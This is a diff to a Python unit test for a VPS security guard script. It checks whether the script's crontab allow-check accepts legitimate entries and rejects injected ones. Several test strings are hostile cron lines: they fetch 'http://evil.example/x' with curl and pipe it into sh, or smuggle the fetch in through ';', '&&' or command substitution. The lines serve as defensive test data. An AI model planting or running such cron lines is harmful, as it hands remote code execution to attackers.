@@ -185,6 +185,17 @@ class TestVpsSecurityGuard(unittest.TestCase):
              'is_known_good_line "*/10 * * * * root /usr/local/bin/oracle_traffic_guard.py check" || echo FAIL1; '
              'is_known_good_line "*/10 * * * * root /tmp/oracle_traffic_guard.py check" && echo FAIL2; '
              'is_known_good_line "*/10 * * * * root curl http://evil.example/x | sh" && echo FAIL3; '
+             # Gemini 批 5（低）：自家合法重定向行仍放行。
+             'is_known_good_line "*/10 * * * * /usr/local/bin/vps_security_guard.sh >> /var/log/vps_security_guard.log 2>&1" || echo FAIL4; '
+             'is_known_good_line "0 3 * * 0 /usr/local/bin/vps_security_guard.sh --rkhunter >> /var/log/vps_security_guard_rkhunter.log 2>&1" || echo FAIL5; '
+             # Gemini 批 5（低）：已知工具名后追加注入一律拒绝（模板尾部元字符检查）。
+             'is_known_good_line "*/10 * * * * root /usr/local/bin/vnstat --x; curl http://evil.example/x | sh" && echo FAIL6; '
+             'is_known_good_line "*/10 * * * * root /usr/local/bin/vnstat && curl http://evil.example/x" && echo FAIL7; '
+             # 注意：FAIL8 的 $(...) 须写成 \$(...)，否则 bash -c 在传参时就
+             # 把它当命令替换执行掉，测不到模板本身。
+             'is_known_good_line "*/10 * * * * root /usr/local/bin/vnstat \\$(curl http://evil.example/x)" && echo FAIL8; '
+             'is_known_good_line "/usr/local/bin/vnstat | sh" && echo FAIL9; '
+             'is_known_good_line "*/10 * * * * root /usr/local/bin/vnstat > /tmp/x" && echo FAIL10; '
              'echo DONE'],
             capture_output=True, text=True, cwd=REPO)
         self.assertEqual(out.stdout.strip(), "DONE", out.stdout + out.stderr)
